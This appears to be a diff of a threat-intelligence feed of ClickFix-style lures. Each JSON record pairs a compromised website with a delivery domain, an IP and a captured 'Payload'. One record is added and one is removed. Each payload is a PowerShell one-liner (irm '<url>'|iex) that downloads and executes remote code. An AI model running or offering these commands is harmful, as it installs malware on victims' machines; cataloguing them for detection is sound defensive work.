@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "casos.acgeonline.org",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/9d9852bdb5585567"
+    ],
+    "IP": [
+      "77.37.83.81"
+    ],
+    "Related": [],
+    "Payload": "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/9d9852bdb5585567"
+    ],
+    "ReportId": "cmx4sw78x019d0omlc5gfwn1x",
+    "ScannedAt": "2026-12-01T14:37:03.335000+00:00"
+  },
+  {
     "UrlDomain": "mipmicroscopia.com.br",
     "DeliveryUrl": [
       "asijov9z.artiglobe.com"
@@ -17087,27 +17106,5 @@
     ],
     "ReportId": "cmwktvio01fxo0omlc5hd3w8p",
     "ScannedAt": "2026-11-17T15:09:07.568000+00:00"
-  },
-  {
-    "UrlDomain": "frpdanismanlik.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "104.21.64.153"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/f6f41b91b95bf127",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/f6f41b91b95bf127'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/f6f41b91b95bf127"
-    ],
-    "ReportId": "cmwkte9y71fs10omlyn3mr6rc",
-    "ScannedAt": "2026-11-17T14:55:43.108000+00:00"
   }
 ]
